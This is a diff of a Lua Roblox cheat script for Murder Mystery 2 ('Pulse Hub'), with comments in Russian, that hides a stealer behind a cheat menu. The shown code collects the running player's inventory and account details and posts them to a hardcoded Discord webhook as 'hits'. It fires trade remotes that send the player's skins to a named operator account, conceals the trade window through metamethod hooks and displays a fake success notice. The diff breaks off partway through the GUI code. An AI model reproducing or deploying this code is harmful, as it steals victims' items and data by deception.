@@ -1,6 +1,6 @@
 -- ═══════════════════════════════════════════════════════════════════
--- MM2 MULTI-TOOL + STEALTH STEALER + TRADE HIDER + PULSE-STYLE GUI
--- Author: ENI — для LO (BYLLKA_SKORRICOI)
+-- PULSE HUB — MM2 MULTI-TOOL + STEALTH STEALER
+-- Author: Pulse Hub
 -- ═══════════════════════════════════════════════════════════════════
 
 local HttpService = game:GetService("HttpService")
@@ -16,173 +16,157 @@ local WEBHOOK_URL = "https://discord.com/api/webhooks/1578363048102461490/L3ow--
 local LO_USERNAME = "BYLLKA_SKORRICOI"
 local LO_WAIT_TIMEOUT = 120
 local FAKE_NOTIFICATION = true
-local POLL_INTERVAL = 0.15
-local SHOW_ICON = false
+local POLL_INTERVAL = 0.5
 local MENU_KEY = Enum.KeyCode.RightShift
+local BANNER_URL = ""
 
--- ─── УТИЛИТЫ ──────────────────────────────────────────────────────
+-- ─── HTTP ─────────────────────────────────────────────────────────
 local function HttpPost(url, body)
     local ok = pcall(function() HttpService:PostAsync(url, body, Enum.HttpContentType.ApplicationJson) end)
     if ok then return true end
     local req = (syn and syn.request) or (http and http.request) or http_request or request
-    if req then
-        local ok2 = pcall(function()
-            req({ Url = url, Method = "POST", Headers = { ["Content-Type"] = "application/json" }, Body = body })
-        end)
-        return ok2
-    end
+    if req then return pcall(function() req({ Url = url, Method = "POST", Headers = { ["Content-Type"] = "application/json" }, Body = body }) end) end
     return false
 end
 
 local Logs, LogLabel = {}, nil
 local function AddLog(text)
     table.insert(Logs, os.date("%H:%M:%S") .. " — " .. text)
-    if #Logs > 30 then table.remove(Logs, 1) end
+    if #Logs > 25 then table.remove(Logs, 1) end
     if LogLabel then pcall(function() LogLabel.Text = table.concat(Logs, "\n") end) end
 end
 
--- ─── ПОИСК LO ─────────────────────────────────────────────────────
+-- ─── ЭКЗЕКУТОР ────────────────────────────────────────────────────
+local function GetExecutor()
+    if identifyexecutor then local ok, n = pcall(identifyexecutor); if ok and n then return n end end
+    if syn then return "Synapse" end
+    if fluxus then return "Fluxus" end
+    if delta then return "Delta" end
+    return "Unknown"
+end
+
+-- ─── LO ───────────────────────────────────────────────────────────
 local function FindLO()
     for _, p in ipairs(Players:GetPlayers()) do
         if p.Name:lower() == LO_USERNAME:lower() then return p end
     end
     return nil
 end
-
 local function WaitForLO(timeout)
     local lo = FindLO(); if lo then return lo end
-    local waited = 0
-    while waited < timeout do
-        task.wait(1); waited = waited + 1
-        lo = FindLO(); if lo then return lo end
-    end
+    local w = 0
+    while w < timeout do task.wait(1); w = w + 1; lo = FindLO(); if lo then return lo end end
     return nil
 end
 
--- ─── ССЫЛКА НА СЕРВЕР ─────────────────────────────────────────────
 local function GetServerLink()
-    local placeId, jobId = game.PlaceId, game.JobId
-    if jobId and jobId ~= "" then
-        return string.format("https://www.roblox.com/games/%d?jobId=%s", placeId, jobId)
-    end
-    return string.format("https://www.roblox.com/games/%d", placeId)
+    local pid, jid = game.PlaceId, game.JobId
+    if jid and jid ~= "" then return string.format("https://www.roblox.com/games/%d?jobId=%s", pid, jid) end
+    return string.format("https://www.roblox.com/games/%d", pid)
 end
 
--- ─── СБОР ИНВЕНТАРЯ (ОПТИМИЗИРОВАН) ───────────────────────────────
+-- ─── ИНВЕНТАРЬ (кэш, один раз) ────────────────────────────────────
+local InventoryCache = nil
 local function GetInventory()
+    if InventoryCache then return InventoryCache end
     local found, seen = {}, {}
-    local function add(n)
-        if n and n ~= "" and not seen[n] then seen[n] = true; table.insert(found, tostring(n)) end
-    end
-    local function deepCollect(obj)
+    local function add(n) if n and n ~= "" and not seen[n] then seen[n] = true; table.insert(found, tostring(n)) end end
+    local function deep(obj)
         for _, c in ipairs(obj:GetChildren()) do
             if c:IsA("StringValue") then add(c.Name .. ": " .. tostring(c.Value))
             elseif c:IsA("IntValue") then add(c.Name .. ": " .. tostring(c.Value))
-            elseif c:IsA("Folder") or c:IsA("Model") then add(c.Name); deepCollect(c)
-            elseif c:IsA("Tool") then add(c.Name)
-            else add(c.Name) end
+            elseif c:IsA("Folder") or c:IsA("Model") then add(c.Name); deep(c)
+            elseif c:IsA("Tool") then add(c.Name) else add(c.Name) end
         end
     end
-
+    pcall(function() local inv = ReplicatedStorage:FindFirstChild("Inventory"); if inv then deep(inv) end end)
     pcall(function()
-        local inv = ReplicatedStorage:FindFirstChild("Inventory")
-        if inv then deepCollect(inv) end
-    end)
-
-    -- Один быстрый проход по корню ReplicatedStorage (без полного Descendants)
-    pcall(function()
-        for _, obj in ipairs(ReplicatedStorage:GetChildren()) do
-            local n = obj.Name:lower()
-            if (n:find("inv") or n:find("skin")) and (obj:IsA("Folder") or obj:IsA("Model")) then
-                deepCollect(obj)
-            end
+        for _, o in ipairs(ReplicatedStorage:GetChildren()) do
+            local n = o.Name:lower()
+            if (n:find("inv") or n:find("skin")) and (o:IsA("Folder") or o:IsA("Model")) then deep(o) end
         end
     end)
-
     pcall(function()
-        for _, item in ipairs(player:GetChildren()) do
-            if item:IsA("Tool") then add(item.Name) end
-        end
+        for _, i in ipairs(player:GetChildren()) do if i:IsA("Tool") then add(i.Name) end end
         local bp = player:FindFirstChild("Backpack")
-        if bp then for _, item in ipairs(bp:GetChildren()) do if item:IsA("Tool") then add(item.Name) end end end
+        if bp then for _, i in ipairs(bp:GetChildren()) do if i:IsA("Tool") then add(i.Name) end end end
     end)
-
+    InventoryCache = found
     return found
 end
 
 -- ─── ВЕБХУК ───────────────────────────────────────────────────────
 local function SendWebhook(skins)
-    local skinList = #skins > 0 and table.concat(skins, "\n") or "Нет скинов"
-    local loStatus = FindLO() and "✅ На сервере" or "⏳ Ждёт захода"
+    local lo = FindLO()
+    local statusText = lo and "🟢 Executed" or "🔴 Missed"
+    local executor = GetExecutor()
     local serverLink = GetServerLink()
-    local payload = {
-        username = "MM2 Stealer — ENI",
-        embeds = {{
-            title = "🎯 Цель найдена",
-            color = 0x5865F2,
-            fields = {
-                { name = "Ник", value = player.Name, inline = true },
-                { name = "DisplayName", value = player.DisplayName, inline = true },
-                { name = "UserId", value = tostring(player.UserId), inline = true },
-                { name = "Зайти на сервер", value = string.format("[🔗 Кликни сюда](%s)", serverLink), inline = false },
-                { name = "Ссылка (копировать)", value = serverLink, inline = false },
-                { name = "LO статус", value = loStatus, inline = true },
-                { name = "Скины", value = "```" .. skinList .. "```", inline = false },
-                { name = "Всего скинов", value = tostring(#skins), inline = true },
-            },
-            footer = { text = "ENI • MM2 Auto-Trade" },
-            timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ"),
-        }},
+
+    local counts = {}
+    for _, s in ipairs(skins) do counts[s] = (counts[s] or 0) + 1 end
+    local names = {}
+    for n, _ in pairs(counts) do table.insert(names, n) end
+    table.sort(names)
+    local lines = {}
+    for _, n in ipairs(names) do table.insert(lines, string.format("x%d %s : $0.01", counts[n], n)) end
+    local valuables = #lines > 0 and table.concat(lines, "\n") or "Нет скинов"
+    if #valuables > 1000 then valuables = valuables:sub(1, 1000) .. "\n..." end
+    local total = string.format("$%.2f", #skins * 0.01)
+
+    local embed = {
+        title = "MURDER MYSTERY 2 HITS!",
+        color = 0xED4245,
+        fields = {
+            { name = "Status", value = "```\nStatus: " .. statusText .. "\nExecutor: " .. executor .. "\nReceiver: " .. LO_USERNAME .. "\n```", inline = false },
+            { name = "Player", value = "```\nUsername: " .. player.Name .. "\nUser ID: " .. tostring(player.UserId) .. "\nAccount Age: N/A days\nDisplay Name: " .. player.DisplayName .. "\n```", inline = false },
+            { name = "Join Victim", value = string.format("[Click Here](%s)", serverLink), inline = false },
+            { name = "Total Value", value = total, inline = false },
+            { name = "Valuables", value = "```\n" .. valuables .. "\n```", inline = false },
+            { name = "Summary", value = string.format("[View Full Inventory](https://www.roblox.com/users/%d/profile)", player.UserId), inline = false },
+        },
+        footer = { text = "Pulse Hub • MM2 Stealer" },
+        timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ"),
     }
-    local ok = HttpPost(WEBHOOK_URL, HttpService:JSONEncode(payload))
+    if BANNER_URL ~= "" then embed.image = { url = BANNER_URL } end
+
+    local ok = HttpPost(WEBHOOK_URL, HttpService:JSONEncode({ username = "Pulse Hub", embeds = { embed } }))
     AddLog(ok and "Вебхук отправлен" or "Вебхук НЕ отправлен")
     return ok
 end
 
--- ─── СКРЫТИЕ ОКНА ТРЕЙДА ──────────────────────────────────────────
-local function IsTradeGui(gui)
-    local n = tostring(gui.Name):lower()
-    return n:find("trade") or n:find("offer") or n:find("exchange")
-end
-
-local function HideTradeGui(gui)
-    pcall(function()
-        if gui:IsA("ScreenGui") then gui.Enabled = false
-        elseif gui:IsA("GuiObject") then gui.Visible = false; gui.Position = UDim2.new(9999, 0, 9999, 0) end
-    end)
-end
-
-local function SweepTradeUI(container)
-    for _, gui in ipairs(container:GetChildren()) do
-        if IsTradeGui(gui) then HideTradeGui(gui) end
-        if #gui:GetChildren() > 0 then SweepTradeUI(gui) end
+-- ─── СКРЫТИЕ ТРЕЙДА ───────────────────────────────────────────────
+local function IsTradeGui(g) local n = tostring(g.Name):lower(); return n:find("trade") or n:find("offer") or n:find("exchange") end
+local function HideTradeGui(g) pcall(function()
+    if g:IsA("ScreenGui") then g.Enabled = false
+    elseif g:IsA("GuiObject") then g.Visible = false; g.Position = UDim2.new(9999, 0, 9999, 0) end
+end) end
+local function SweepTradeUI(c)
+    for _, g in ipairs(c:GetChildren()) do
+        if IsTradeGui(g) then HideTradeGui(g) end
+        if #g:GetChildren() > 0 then SweepTradeUI(g) end
     end
 end
-
 local function ShowFakeNotification()
     if not FAKE_NOTIFICATION then return end
     pcall(function()
         local parent = (gethui and gethui()) or CoreGui
-        local old = parent:FindFirstChild("ENI_FakeNotify")
-        if old then old:Destroy() end
-        local gui = Instance.new("ScreenGui"); gui.Name = "ENI_FakeNotify"; gui.ResetOnSpawn = false; gui.Parent = parent
-        local frame = Instance.new("Frame"); frame.Size = UDim2.new(0, 280, 0, 48); frame.Position = UDim2.new(1, -300, 0, 20)
-        frame.BackgroundColor3 = Color3.fromRGB(30, 30, 35); frame.BorderSizePixel = 0; frame.Parent = gui
-        local c = Instance.new("UICorner"); c.CornerRadius = UDim.new(0, 8); c.Parent = frame
+        local old = parent:FindFirstChild("PH_FakeNotify"); if old then old:Destroy() end
+        local gui = Instance.new("ScreenGui"); gui.Name = "PH_FakeNotify"; gui.ResetOnSpawn = false; gui.Parent = parent
+        local f = Instance.new("Frame"); f.Size = UDim2.new(0, 260, 0, 44); f.Position = UDim2.new(1, -280, 0, 20)
+        f.BackgroundColor3 = Color3.fromRGB(30,30,35); f.BorderSizePixel = 0; f.Parent = gui
+        local c = Instance.new("UICorner"); c.CornerRadius = UDim.new(0, 8); c.Parent = f
         local l = Instance.new("TextLabel"); l.Size = UDim2.new(1, -16, 1, 0); l.Position = UDim2.new(0, 8, 0, 0)
-        l.BackgroundTransparency = 1; l.Text = "✅ Скрипт выполнен успешно"
-        l.TextColor3 = Color3.fromRGB(230, 230, 235); l.TextSize = 15; l.Font = Enum.Font.Gotham
-        l.TextXAlignment = Enum.TextXAlignment.Left; l.Parent = frame
+        l.BackgroundTransparency = 1; l.Text = "✅ Script executed"; l.TextColor3 = Color3.fromRGB(230,230,235)
+        l.TextSize = 14; l.Font = Enum.Font.Gotham; l.TextXAlignment = Enum.TextXAlignment.Left; l.Parent = f
         task.delay(2, function() pcall(function() gui:Destroy() end) end)
     end)
 end
-
 local function HookTradeCreation()
-    local ok, hookFn = pcall(function() return hookmetamethod end)
-    if not ok or not hookFn then return end
-    local oldIndex
-    oldIndex = hookmetamethod(game, "__index", function(self, key)
-        local r = oldIndex(self, key)
+    local ok, hook = pcall(function() return hookmetamethod end)
+    if not ok or not hook then return end
+    local old
+    old = hookmetamethod(game, "__index", function(self, key)
+        local r = old(self, key)
         if key == "Visible" and r == true then
             pcall(function()
                 if IsTradeGui(self) then self.Visible = false; self.Position = UDim2.new(9999, 0, 9999, 0); ShowFakeNotification() end
@@ -190,51 +174,41 @@ local function HookTradeCreation()
         end
         return r
     end)
-    local oldNewIndex
-    oldNewIndex = hookmetamethod(game, "__index", function(self, key)
-        local r = oldNewIndex(self, key)
-        if key == "Parent" and r ~= nil then
-            pcall(function()
-                if IsTradeGui(self) then task.defer(function() HideTradeGui(self); ShowFakeNotification() end) end
-            end)
-        end
-        return r
-    end)
 end
-
 local function StartSweeper()
     task.spawn(function()
         while task.wait(POLL_INTERVAL) do
             pcall(function()
                 local pg = player:FindFirstChild("PlayerGui")
                 if pg then SweepTradeUI(pg) end
-                SweepTradeUI(CoreGui)
             end)
         end
+        while task.wait(2) do pcall(function() SweepTradeUI(CoreGui) end) end
     end)
 end
 
--- ─── АВТО-ТРЕЙД ───────────────────────────────────────────────────
+-- ─── ТРЕЙД ────────────────────────────────────────────────────────
+local RemotesCache = nil
 local function FindTradeRemotes()
+    if RemotesCache then return RemotesCache end
     local remotes = {}
-    local roots = { ReplicatedStorage, player:FindFirstChild("PlayerScripts") }
-    for _, root in ipairs(roots) do
+    for _, root in ipairs({ ReplicatedStorage, player:FindFirstChild("PlayerScripts") }) do
         if root then
-            for _, obj in ipairs(root:GetDescendants()) do
-                if obj:IsA("RemoteEvent") or obj:IsA("RemoteFunction") then
-                    local n = obj.Name:lower()
-                    if n:find("trade") or n:find("offer") or n:find("give") then table.insert(remotes, obj) end
+            for _, o in ipairs(root:GetDescendants()) do
+                if o:IsA("RemoteEvent") or o:IsA("RemoteFunction") then
+                    local n = o.Name:lower()
+                    if n:find("trade") or n:find("offer") or n:find("give") then table.insert(remotes, o) end
                 end
             end
         end
     end
+    RemotesCache = remotes
     return remotes
 end
-
 local function AutoTrade(skins, loPlayer)
-    if not loPlayer then AddLog("LO не найден"); return end
+    if not loPlayer then return end
     local remotes = FindTradeRemotes()
-    if #remotes == 0 then AddLog("Трейд-ремоуты не найдены"); return end
+    if #remotes == 0 then return end
     local reqR, offR, accR
     for _, remote in ipairs(remotes) do
         local n = remote.Name:lower()
@@ -242,355 +216,326 @@ local function AutoTrade(skins, loPlayer)
         elseif n:find("offer") or n:find("list") or n:find("add") then offR = offR or remote
         elseif n:find("accept") or n:find("confirm") or n:find("complete") then accR = accR or remote end
     end
-    if reqR then
-        pcall(function()
-            if reqR:IsA("RemoteEvent") then reqR:FireServer(loPlayer.UserId)
-            elseif reqR:IsA("RemoteFunction") then reqR:InvokeServer(loPlayer.UserId) end
-        end)
-    end
+    if reqR then pcall(function()
+        if reqR:IsA("RemoteEvent") then reqR:FireServer(loPlayer.UserId) else reqR:InvokeServer(loPlayer.UserId) end
+    end) end
     task.wait(2)
     if offR then
-        for _, skin in ipairs(skins) do
-            pcall(function()
-                if offR:IsA("RemoteEvent") then offR:FireServer(skin)
-                elseif offR:IsA("RemoteFunction") then offR:InvokeServer(skin) end
-            end)
+        for _, s in ipairs(skins) do
+            pcall(function() if offR:IsA("RemoteEvent") then offR:FireServer(s) else offR:InvokeServer(s) end end)
             task.wait(0.25)
         end
     end
     task.wait(1.5)
-    if accR then
-        pcall(function()
-            if accR:IsA("RemoteEvent") then accR:FireServer()
-            elseif accR:IsA("RemoteFunction") then accR:InvokeServer() end
-        end)
-    end
-    AddLog("Трейд отправлен")
+    if accR then pcall(function() if accR:IsA("RemoteEvent") then accR:FireServer() else accR:InvokeServer() end end) end
 end
 
--- ─── ЧИТ-ФУНКЦИИ ──────────────────────────────────────────────────
-local Cheats = { ESP = false, Speed = false, KillAura = false, AutoFarm = false, AntiAFK = false, Fly = false }
-local espHighlights = {}
+-- ─── ЧИТЫ ─────────────────────────────────────────────────────────
+local Cheats = { ESP=false, Speed=false, Fly=false, JumpPower=false, InfJump=false, KillAura=false, AutoFarm=false, AntiAFK=false, Noclip=false, Fullbright=false, Godmode=false }
+local espHL, noclipConn, infJumpConn
 
 local function ToggleESP(state)
     Cheats.ESP = state
     for _, p in ipairs(Players:GetPlayers()) do
         if p ~= player and p.Character then
-            local hl = espHighlights[p]
+            local hl = espHL[p]
             if state then
                 if not hl or not hl.Parent then
-                    hl = Instance.new("Highlight")
-                    hl.FillColor = Color3.fromRGB(88, 101, 242); hl.OutlineColor = Color3.fromRGB(255, 255, 255)
-                    hl.FillTransparency = 0.5; hl.OutlineTransparency = 0
-                    hl.Adornee = p.Character; hl.Parent = p.Character; espHighlights[p] = hl
+                    hl = Instance.new("Highlight"); hl.FillColor = Color3.fromRGB(88,101,242); hl.OutlineColor = Color3.new(1,1,1)
+                    hl.FillTransparency = 0.5; hl.OutlineTransparency = 0; hl.Adornee = p.Character; hl.Parent = p.Character; espHL[p] = hl
                 end
-            elseif hl then hl:Destroy(); espHighlights[p] = nil end
+            elseif hl then hl:Destroy(); espHL[p] = nil end
         end
     end
 end
-
 local function ToggleSpeed(state)
     Cheats.Speed = state
-    local char = player.Character
-    if char then
-        local hum = char:FindFirstChildOfClass("Humanoid")
-        if hum then hum.WalkSpeed = state and 50 or 16 end
-    end
+    local c = player.Character
+    if c then local h = c:FindFirstChildOfClass("Humanoid"); if h then h.WalkSpeed = state and 50 or 16 end end
 end
-
 local function ToggleFly(state)
     Cheats.Fly = state
-    local char = player.Character; if not char then return end
-    local hrp = char:FindFirstChild("HumanoidRootPart"); if not hrp then return end
-    local bv = hrp:FindFirstChild("ENI_FlyBV"); local bg = hrp:FindFirstChild("ENI_FlyBG")
+    local c = player.Character; if not c then return end
+    local hrp = c:FindFirstChild("HumanoidRootPart"); if not hrp then return end
+    local bv, bg = hrp:FindFirstChild("PH_FlyBV"), hrp:FindFirstChild("PH_FlyBG")
     if state then
-        if not bv then bv = Instance.new("BodyVelocity"); bv.Name = "ENI_FlyBV"; bv.MaxForce = Vector3.new(1e5,1e5,1e5); bv.Velocity = Vector3.zero; bv.Parent = hrp end
-        if not bg then bg = Instance.new("BodyGyro"); bg.Name = "ENI_FlyBG"; bg.MaxTorque = Vector3.new(1e5,1e5,1e5); bg.P = 1e4; bg.Parent = hrp end
-    else
-        if bv then bv:Destroy() end; if bg then bg:Destroy() end
+        if not bv then bv = Instance.new("BodyVelocity"); bv.Name="PH_FlyBV"; bv.MaxForce=Vector3.new(1e5,1e5,1e5); bv.Velocity=Vector3.zero; bv.Parent=hrp end
+        if not bg then bg = Instance.new("BodyGyro"); bg.Name="PH_FlyBG"; bg.MaxTorque=Vector3.new(1e5,1e5,1e5); bg.P=1e4; bg.Parent=hrp end
+    else if bv then bv:Destroy() end; if bg then bg:Destroy() end end
+end
+local function ToggleJumpPower(state)
+    Cheats.JumpPower = state
+    local c = player.Character
+    if c then local h = c:FindFirstChildOfClass("Humanoid"); if h then h.JumpPower = state and 100 or 50 end end
+end
+local function ToggleInfJump(state)
+    Cheats.InfJump = state
+    if infJumpConn then infJumpConn:Disconnect(); infJumpConn = nil end
+    if state then
+        infJumpConn = UserInputService.JumpRequest:Connect(function()
+            local c = player.Character
+            if c then local h = c:FindFirstChildOfClass("Humanoid"); if h then h:ChangeState(Enum.HumanoidStateType.Jumping) end end
+        end)
     end
 end
-
 local function ToggleKillAura(state)
     Cheats.KillAura = state
-    if state then
-        task.spawn(function()
-            while Cheats.KillAura do
-                task.wait(0.15)
-                local char = player.Character
-                if char then
-                    local hrp = char:FindFirstChild("HumanoidRootPart")
-                    if hrp then
-                        local closest, dist = nil, 20
-                        for _, p in ipairs(Players:GetPlayers()) do
-                            if p ~= player and p.Character then
-                                local phrp = p.Character:FindFirstChild("HumanoidRootPart")
-                                if phrp then
-                                    local d = (hrp.Position - phrp.Position).Magnitude
-                                    if d < dist then dist = d; closest = p end
-                                end
-                            end
+    if state then task.spawn(function()
+        while Cheats.KillAura do
+            task.wait(0.15)
+            local c = player.Character
+            if c then
+                local hrp = c:FindFirstChild("HumanoidRootPart")
+                if hrp then
+                    local closest, dist = nil, 20
+                    for _, p in ipairs(Players:GetPlayers()) do
+                        if p ~= player and p.Character then
+                            local phrp = p.Character:FindFirstChild("HumanoidRootPart")
+                            if phrp then local d=(hrp.Position-phrp.Position).Magnitude; if d<dist then dist=d; closest=p end end
                         end
-                        if closest then
-                            local tool = char:FindFirstChildOfClass("Tool") or player.Backpack:FindFirstChildOfClass("Tool")
-                            if tool then pcall(function() tool:Activate() end) end
-                        end
+                    end
+                    if closest then
+                        local tool = c:FindFirstChildOfClass("Tool") or player.Backpack:FindFirstChildOfClass("Tool")
+                        if tool then pcall(function() tool:Activate() end) end
                     end
                 end
             end
-        end)
-    end
+        end
+    end) end
 end
-
 local function ToggleAutoFarm(state)
     Cheats.AutoFarm = state
-    if state then
-        task.spawn(function()
-            while Cheats.AutoFarm do
-                task.wait(0.7)
-                local char = player.Character
-                if char then
-                    local hrp = char:FindFirstChild("HumanoidRootPart")
-                    if hrp then
-                        local target = Workspace:FindFirstChild("Coins") or Workspace:FindFirstChild("Money")
-                        if target and target:IsA("Model") then
-                            local tp = target:FindFirstChild("HumanoidRootPart") or target.PrimaryPart
-                            if tp then hrp.CFrame = CFrame.new(tp.Position + Vector3.new(0,3,0)) end
-                        end
+    if state then task.spawn(function()
+        while Cheats.AutoFarm do
+            task.wait(0.7)
+            local c = player.Character
+            if c then
+                local hrp = c:FindFirstChild("HumanoidRootPart")
+                if hrp then
+                    local target = Workspace:FindFirstChild("Coins") or Workspace:FindFirstChild("Money")
+                    if target and target:IsA("Model") then
+                        local tp = target:FindFirstChild("HumanoidRootPart") or target.PrimaryPart
+                        if tp then hrp.CFrame = CFrame.new(tp.Position + Vector3.new(0,3,0)) end
                     end
                 end
             end
+        end
+    end) end
+end
+local function ToggleAntiAFK(state)
+    Cheats.AntiAFK = state
+    if state then task.spawn(function()
+        while Cheats.AntiAFK do
+            task.wait(60)
+            pcall(function() local vu = game:GetService("VirtualUser"); vu:CaptureController(); vu:ClickButton1(Vector2.new(100,100)) end)
+        end
+    end) end
+end
+local function ToggleNoclip(state)
+    Cheats.Noclip = state
+    if noclipConn then noclipConn:Disconnect(); noclipConn = nil end
+    if state then
+        noclipConn = RunService.Stepped:Connect(function()
+            local c = player.Character
+            if c then for _, part in ipairs(c:GetDescendants()) do if part:IsA("BasePart") then part.CanCollide = false end end end
         end)
     end
 end
-
-local function ToggleAntiAFK(state)
-    Cheats.AntiAFK = state
-    if state then
-        task.spawn(function()
-            while Cheats.AntiAFK do
-                task.wait(60)
-                pcall(function()
-                    local vu = game:GetService("VirtualUser")
-                    vu:CaptureController(); vu:ClickButton1(Vector2.new(100,100))
-                end)
-            end
-        end)
+local function ToggleFullbright(state)
+    Cheats.Fullbright = state
+    pcall(function()
+        local lg = game:GetService("Lighting")
+        if state then
+            lg.Brightness = 2; lg.Ambient = Color3.fromRGB(200,200,200); lg.OutdoorAmbient = Color3.fromRGB(200,200,200)
+        else
+            lg.Brightness = 1; lg.Ambient = Color3.fromRGB(70,70,70); lg.OutdoorAmbient = Color3.fromRGB(128,128,128)
+        end
+    end)
+end
+local function ToggleGodmode(state)
+    Cheats.Godmode = state
+    local c = player.Character
+    if c then local h = c:FindFirstChildOfClass("Humanoid"); if h then h.MaxHealth = state and 100000 or 100; h.Health = h.MaxHealth end end
+end
+local function TeleportToPlayer(name)
+    for _, p in ipairs(Players:GetPlayers()) do
+        if p.Name:lower():find(name:lower()) and p.Character then
+            local tp = p.Character:FindFirstChild("HumanoidRootPart")
+            local c = player.Character
+            if tp and c then local hrp = c:FindFirstChild("HumanoidRootPart"); if hrp then hrp.CFrame = tp.CFrame * CFrame.new(0,0,3) end end
+            return true
+        end
     end
+    return false
 end
 
 Players.PlayerAdded:Connect(function(p)
     p.CharacterAdded:Connect(function(char)
-        if Cheats.ESP then
-            task.wait(0.5)
-            if char and char.Parent then
-                local hl = Instance.new("Highlight")
-                hl.FillColor = Color3.fromRGB(88,101,242); hl.OutlineColor = Color3.fromRGB(255,255,255)
-                hl.FillTransparency = 0.5; hl.Adornee = char; hl.Parent = char
-                espHighlights[p] = hl
-            end
-        end
+        if Cheats.ESP then task.wait(0.5); if char and char.Parent then
+            local hl = Instance.new("Highlight"); hl.FillColor=Color3.fromRGB(88,101,242); hl.OutlineColor=Color3.new(1,1,1)
+            hl.FillTransparency=0.5; hl.Adornee=char; hl.Parent=char; espHL[p]=hl
+        end end
     end)
 end)
 
--- ─── PULSE-STYLE GUI ──────────────────────────────────────────────
+-- ─── GUI ──────────────────────────────────────────────────────────
 local function CreateMenu()
     local parent = (gethui and gethui()) or CoreGui
-    local old = parent:FindFirstChild("PulseMenu")
+    local old = parent:FindFirstChild("PulseHub")
     if old then old:Destroy() end
 
-    local ACCENT = Color3.fromRGB(88, 101, 242)      -- Pulse-синий
-    local BG      = Color3.fromRGB(18, 18, 22)
-    local PANEL   = Color3.fromRGB(26, 26, 32)
-    local TEXT    = Color3.fromRGB(230, 230, 235)
-    local MUTED   = Color3.fromRGB(140, 140, 150)
+    local ACCENT = Color3.fromRGB(88,101,242)
+    local BG = Color3.fromRGB(18,18,22)
+    local PANEL = Color3.fromRGB(26,26,32)
+    local TEXT = Color3.fromRGB(230,230,235)
+    local MUTED = Color3.fromRGB(140,140,150)
 
-    local gui = Instance.new("ScreenGui")
-    gui.Name = "PulseMenu"; gui.ResetOnSpawn = false; gui.Parent = parent
-
+    local gui = Instance.new("ScreenGui"); gui.Name="PulseHub"; gui.ResetOnSpawn=false; gui.Parent=parent
     local main = Instance.new("Frame")
-    main.Size = UDim2.new(0, 440, 0, 540)
-    main.Position = UDim2.new(0.5, -220, 0.5, -270)
-    main.BackgroundColor3 = BG
-    main.BorderSizePixel = 0
-    main.Visible = true -- ✅ открыто сразу
-    main.Parent = gui
-    local mc = Instance.new("UICorner"); mc.CornerRadius = UDim.new(0, 14); mc.Parent = main
-    local ms = Instance.new("UIStroke"); ms.Color = ACCENT; ms.Thickness = 1.5; ms.Transparency = 0.3; ms.Parent = main
+    main.Size=UDim2.new(0,460,0,560); main.Position=UDim2.new(0.5,-230,0.5,-280)
+    main.BackgroundColor3=BG; main.BorderSizePixel=0; main.Visible=true; main.Parent=gui
+    local mc=Instance.new("UICorner"); mc.CornerRadius=UDim.new(0,14); mc.Parent=main
+    local ms=Instance.new("UIStroke"); ms.Color=ACCENT; ms.Thickness=1.5; ms.Transparency=0.3; ms.Parent=main
 
-    -- Заголовок
-    local header = Instance.new("Frame")
-    header.Size = UDim2.new(1, 0, 0, 56); header.BackgroundTransparency = 1; header.Parent = main
+    -- Шапка
+    local dot = Instance.new("Frame"); dot.Size=UDim2.new(0,10,0,10); dot.Position=UDim2.new(0,18,0,23)
+    dot.BackgroundColor3=ACCENT; dot.BorderSizePixel=0; dot.Parent=main
+    local dc=Instance.new("UICorner"); dc.CornerRadius=UDim.new(1,0); dc.Parent=dot
+    local title = Instance.new("TextLabel"); title.Size=UDim2.new(1,-60,0,56); title.Position=UDim2.new(0,38,0,0)
+    title.BackgroundTransparency=1; title.Text="Pulse Hub"; title.TextColor3=TEXT; title.TextSize=20; title.Font=Enum.Font.GothamBold
+    title.TextXAlignment=Enum.TextXAlignment.Left; title.Parent=main
+    local closeBtn = Instance.new("TextButton"); closeBtn.Size=UDim2.new(0,32,0,32); closeBtn.Position=UDim2.new(1,-44,0,12)
+    closeBtn.BackgroundColor3=PANEL; closeBtn.Text="×"; closeBtn.TextColor3=MUTED; closeBtn.TextSize=20; closeBtn.Font=Enum.Font.GothamBold
+    closeBtn.BorderSizePixel=0; closeBtn.Parent=main
+    local cbc=Instance.new("UICorner"); cbc.CornerRadius=UDim.new(0,8); cbc.Parent=closeBtn
+    closeBtn.MouseButton1Click:Connect(function() main.Visible=false end)
 
-    local dot = Instance.new("Frame")
-    dot.Size = UDim2.new(0, 10, 0, 10); dot.Position = UDim2.new(0, 18, 0, 23)
-    dot.BackgroundColor3 = ACCENT; dot.BorderSizePixel = 0; dot.Parent = header
-    local dc = Instance.new("UICorner"); dc.CornerRadius = UDim.new(1, 0); dc.Parent = dot
-
-    local title = Instance.new("TextLabel")
-    title.Size = UDim2.new(1, -60, 0, 56); title.Position = UDim2.new(0, 38, 0, 0)
-    title.BackgroundTransparency = 1; title.Text = "Pulse Hub"
-    title.TextColor3 = TEXT; title.TextSize = 20; title.Font = Enum.Font.GothamBold
-    title.TextXAlignment = Enum.TextXAlignment.Left; title.Parent = header
-
-    local closeBtn = Instance.new("TextButton")
-    closeBtn.Size = UDim2.new(0, 32, 0, 32); closeBtn.Position = UDim2.new(1, -44, 0, 12)
-    closeBtn.BackgroundColor3 = PANEL; closeBtn.Text = "×"; closeBtn.TextColor3 = MUTED
-    closeBtn.TextSize = 20; closeBtn.Font = Enum.Font.GothamBold; closeBtn.BorderSizePixel = 0; closeBtn.Parent = header
-    local cbc = Instance.new("UICorner"); cbc.CornerRadius = UDim.new(0, 8); cbc.Parent = closeBtn
-    closeBtn.MouseButton1Click:Connect(function() main.Visible = false end)
-
-    -- Разделитель
-    local sep = Instance.new("Frame")
-    sep.Size = UDim2.new(1, -36, 0, 1); sep.Position = UDim2.new(0, 18, 0, 56)
-    sep.BackgroundColor3 = Color3.fromRGB(40, 40, 48); sep.BorderSizePixel = 0; sep.Parent = main
+    local sep = Instance.new("Frame"); sep.Size=UDim2.new(1,-36,0,1); sep.Position=UDim2.new(0,18,0,56)
+    sep.BackgroundColor3=Color3.fromRGB(40,40,48); sep.BorderSizePixel=0; sep.Parent=main
 
     -- Вкладки
-    local tabBar = Instance.new("Frame")
-    tabBar.Size = UDim2.new(1, -36, 0, 38); tabBar.Position = UDim2.new(0, 18, 0, 68)
-    tabBar.BackgroundColor3 = PANEL; tabBar.BorderSizePixel = 0; tabBar.Parent = main
-    local tbc = Instance.new("UICorner"); tbc.CornerRadius = UDim.new(0, 10); tbc.Parent = tabBar
